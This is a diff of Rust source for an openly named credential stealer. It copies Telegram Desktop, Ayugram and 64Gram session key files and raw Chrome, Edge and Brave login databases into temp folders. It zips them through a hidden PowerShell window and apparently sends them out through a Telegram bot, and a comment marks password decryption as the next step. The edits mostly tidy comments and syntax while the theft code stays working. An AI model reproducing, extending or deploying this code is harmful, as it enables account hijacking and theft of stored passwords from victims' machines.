@@ -4,20 +4,16 @@ use crate::telegram::{send_message, send_file};
 use std::fs;
 use std::path::Path;
 
-// BUGFIX #10: was copying ALL tdata via robocopy /E — huge, hit TG 50MB limit.
-//   now copies login-minimal: key_datas + D877F783D5D3EF8C{0,1,2...} only.
-//   also added Ayugram + 64Gram paths.
+// login-minimal tdata copy: key_datas + D877F783D5D3EF8C{,0,1,...} only.
+// targets: Telegram Desktop, Ayugram, 64Gram
 pub fn steal_telegram(client: &Client) {
     send_message(client, "<b>Telegram Stealer</b>\n<pre>scanning tdata...</pre>");
 
     let appdata = match std::env::var("APPDATA") {
         Ok(v) => v,
-        Err(_) => {
-            return send_message(client, "<b>Error</b>\n<pre>APPDATA env missing</pre>");
-        }
+        Err(_) => return send_message(client, "<b>Error</b>\n<pre>APPDATA env missing</pre>"),
     };
 
-    // (folder name under APPDATA, label for our staging)
     let targets = [
         ("Telegram Desktop", "tg"),
         ("Ayugram",          "ayu"),
@@ -36,21 +32,18 @@ pub fn steal_telegram(client: &Client) {
         let staging = format!("{}\\{}", temp_dir, label);
         let _ = fs::create_dir_all(&staging);
 
-        // 1. copy root key_datas (main auth key, encrypted w/ local passcode or default)
         let root_key = format!("{}\\key_datas", tdata_path);
         if Path::new(&root_key).exists() {
             let _ = fs::copy(&root_key, format!("{}\\key_datas", staging));
         }
 
-        // 2. copy all D877F783D5D3EF8C{,0,1,2,...} dirs (per-account keys + configs)
         if let Ok(entries) = fs::read_dir(&tdata_path) {
             for entry in entries.flatten() {
                 let name = entry.file_name().to_string_lossy().to_string();
                 if name.starts_with("D877F783D5D3EF8C") {
                     let src = entry.path();
                     let dst = format!("{}\\{}", staging, name);
-                    // xcopy /E /I /Q /H /Y — quiet recursive, including hidden
-                    let _ = Command::new("cmd.exe").args(&[
+                    let _ = Command::new("cmd.exe").args([
                         "/C", "xcopy", &src.to_string_lossy(), &dst,
                         "/E", "/I", "/Q", "/H", "/Y",
                     ]).output();
@@ -65,14 +58,13 @@ pub fn steal_telegram(client: &Client) {
         return send_message(client, "<b>Error</b>\n<pre>none of Telegram/Ayugram/64Gram installed</pre>");
     }
 
-    // zip via PowerShell
     let zip_path = "C:\\Windows\\Temp\\tdata.zip";
     let ps = format!(
         "Compress-Archive -Path '{}\\*' -DestinationPath '{}' -Force",
         temp_dir, zip_path
     );
     let _ = Command::new("powershell")
-        .args(&["-WindowStyle", "Hidden", "-NoProfile", "-Command", &ps])
+        .args(["-WindowStyle", "Hidden", "-NoProfile", "-Command", &ps])
         .output();
 
     if Path::new(zip_path).exists() {
@@ -89,8 +81,7 @@ pub fn steal_telegram(client: &Client) {
     let _ = fs::remove_dir_all(temp_dir);
 }
 
-// chrome/edge raw files. real password decryption is a separate module —
-// needs DPAPI + AES-GCM v10 unwrap. for now: collect raw Login Data + Local State.
+// raw Chrome/Edge/Brave artifacts. decryption TODO (DPAPI + AES-GCM v10)
 pub fn steal(client: &Client) {
     send_message(client, "<b>Stealer</b>\n<pre>collecting raw artifacts...</pre>");
     let temp_dir = "C:\\Windows\\Temp\\stolen_data";
@@ -113,7 +104,7 @@ pub fn steal(client: &Client) {
                 if meta.is_file() {
                     let _ = fs::copy(&full, format!("{}\\{}", temp_dir, name));
                 } else if meta.is_dir() {
-                    let _ = Command::new("cmd").args(&[
+                    let _ = Command::new("cmd").args([
                         "/C", "xcopy", &full, &format!("{}\\{}", temp_dir, name),
                         "/E", "/I", "/Q", "/Y",
                     ]).output();
@@ -128,7 +119,7 @@ pub fn steal(client: &Client) {
         temp_dir, zip_path
     );
     let _ = Command::new("powershell")
-        .args(&["-WindowStyle", "Hidden", "-NoProfile", "-Command", &ps])
+        .args(["-WindowStyle", "Hidden", "-NoProfile", "-Command", &ps])
         .output();
 
     if fs::metadata(zip_path).is_ok() {
